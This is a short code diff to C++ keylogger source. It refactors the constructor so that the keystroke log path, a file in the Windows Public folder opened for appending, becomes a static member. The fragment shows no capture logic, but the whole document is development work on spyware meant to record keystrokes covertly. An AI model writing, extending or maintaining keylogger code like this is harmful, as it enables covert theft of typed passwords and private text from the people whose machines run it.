@@ -1,10 +1,12 @@
 #include <keylogger.h>
 
 std::ofstream Keylogger::kblog;
+std::string Keylogger::logPath;
 wchar_t* Keylogger::key = nullptr;
 
 Keylogger::Keylogger(wchar_t* k) {
-    kblog = std::ofstream("C:\\Users\\Public\\kb_log.txt", std::ios::app);
+    logPath = "C:\\Users\\Public\\kb_log.txt";
+    kblog = std::ofstream(logPath, std::ios::app);
     key = k;
 }
 
